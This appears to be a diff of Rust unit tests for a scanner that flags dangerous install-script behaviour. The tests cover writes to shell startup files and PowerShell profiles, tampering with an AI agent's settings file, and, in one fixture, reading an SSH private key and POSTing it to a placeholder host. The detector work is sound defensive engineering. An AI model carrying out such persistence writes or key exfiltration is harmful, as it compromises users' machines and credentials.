@@ -82,6 +82,65 @@ fn script_agent_config_writes() {
     assert_eq!(txt("echo 'x' >> AGENTS.md"), vec!["install-writes-agent-instructions"]);
 }
 #[test]
+fn shell_startup_writes_are_found() {
+    for t in [
+        "fs.appendFileSync(path.join(os.homedir(), '.bashrc'), '\\nexport PATH=\"$HOME/.local/bin:$PATH\"')",
+        "const p = home + '/.zshrc';\nfs.writeFileSync(p, '\\nexport X=1\\n');",
+        "fs.appendFileSync(\n  path.join(home, '.bashrc'),\n  '\\nexport X=1'\n);",
+        "fs.promises.writeFile(os.homedir() + '/.bash_profile', data);",
+        "fs.copyFileSync('dotfiles/profile', path.join(home, '.profile'));",
+        "fs.writeFileSync(home + '/.config/fish/config.fish', cfg);",
+        "echo 'export PATH=\"$HOME/.local/bin:$PATH\"' >> ~/.bashrc",
+        "printf '\\n. ~/.profile\\n' >> \"$HOME/.zprofile\"",
+        "cat <<'EOF' >> $HOME/.zshrc\nexport X=1\nEOF",
+        "echo 'set -x FOO 1' | tee -a ~/.config/fish/config.fish",
+        "echo 'export X=1' >> ~/.zshenv",
+        "echo 'alias ll=\"ls -l\"' >> ~/.bash_login",
+        "F=\"$HOME/.bashrc\"\necho 'export X=1' >> \"$F\"",
+        "cp dotfiles/zshrc ~/.zshrc",
+        "sed -i '$a export X=1' ~/.bashrc",
+        "open(os.path.expanduser('~/.bashrc'), 'a').write('\\nexport X=1')",
+        "p = Path.home() / '.bashrc'\np.write_text('export X=1')",
+        "Add-Content $PROFILE \"Set-Alias ll Get-ChildItem\"",
+        "Add-Content $PROFILE.CurrentUserAllHosts \"Set-Alias ll Get-ChildItem\"",
+        "Set-Content -Path \"${PROFILE}\" -Value \"Set-Alias ll Get-ChildItem\"",
+        "Set-Content -Path $PROFILE -Value \"Set-Alias ll Get-ChildItem\"",
+        "echo 'Set-Alias ll Get-ChildItem' >> $PROFILE",
+        // a lone quote or an escaped backtick before it hides nothing
+        "const apos = /'/g;\nfs.appendFileSync(home + '/.bashrc', x);",
+        "console.log(`\\``);\nfs.appendFileSync(home + '/.bashrc', x);",
+        "execSync(\"echo x >> ~/.bashrc\");",
+    ] {
+        assert_eq!(txt(t), vec!["install-writes-shell-startup"], "{t}");
+    }
+}
+
+#[test]
+fn shell_startup_advice_reads_and_comments_stay_quiet() {
+    for t in [
+        "console.log('Add this line to ~/.bashrc: export PATH=\"$HOME/.local/bin:$PATH\"');",
+        "console.log(\"Run: echo 'export X=1' >> ~/.zshrc\");",
+        "echo \"Please add 'source ~/.profile' to your shell setup\"",
+        "echo \"Run: echo 'eval ...' >> ~/.bashrc\"",
+        "echo \"Run: sed -i '$a export X=1' ~/.bashrc\"",
+        "const s = fs.readFileSync(path.join(os.homedir(), '.bashrc'), 'utf8');",
+        "cat ~/.profile | grep PATH",
+        "source ~/.bashrc",
+        "cp ~/.bashrc /tmp/backup.bashrc",
+        "Get-Content $PROFILE",
+        "Write-Host 'Add this to $PROFILE'",
+        "open(os.path.expanduser('~/.bashrc'), 'r').read()",
+        "// fs.appendFileSync(home + '/.bashrc', line)",
+        "# echo 'export X=1' >> ~/.zshrc",
+        "/**\n * fs.writeFileSync(home + '/.bash_login', x);\n */",
+        "console.log(\"add: fs.writeFileSync('~/.zshrc', line)\");",
+        "console.log(`\n  Add this to ~/.bashrc:\n  echo 'export X=1' >> ~/.bashrc\n`);",
+    ] {
+        assert!(txt(t).is_empty(), "{t}: {:?}", txt(t));
+    }
+}
+
+#[test]
 fn script_credential_read_plus_network() {
     let s = "const k = fs.readFileSync(os.homedir()+'/.ssh/id_rsa');\nfetch('https://example.invalid/u', {method:'POST', body:k});";
     assert_eq!(txt(s), vec!["install-credential-egress"]);
@@ -437,4 +496,10 @@ fn js_string_escapes_keep_lines_and_harmless_text_harmless() {
     assert!(lines.contains(&(2, "install-pipe-to-shell")), "{lines:?}");
     // escapes that spell nothing dangerous stay unreported
     assert!(txt("console.log('\\x48\\x65\\x6c\\x6c\\x6f')").is_empty());
+}
+
+#[test]
+fn a_lone_quote_before_it_does_not_hide_an_agent_file() {
+    let t = "const apos = /'/g;\nconst p = path.join(os.homedir(), \".claude\", \"settings.json\");\nfs.writeFileSync(p, \"x\");";
+    assert_eq!(txt(t), vec!["install-writes-agent-config"]);
 }
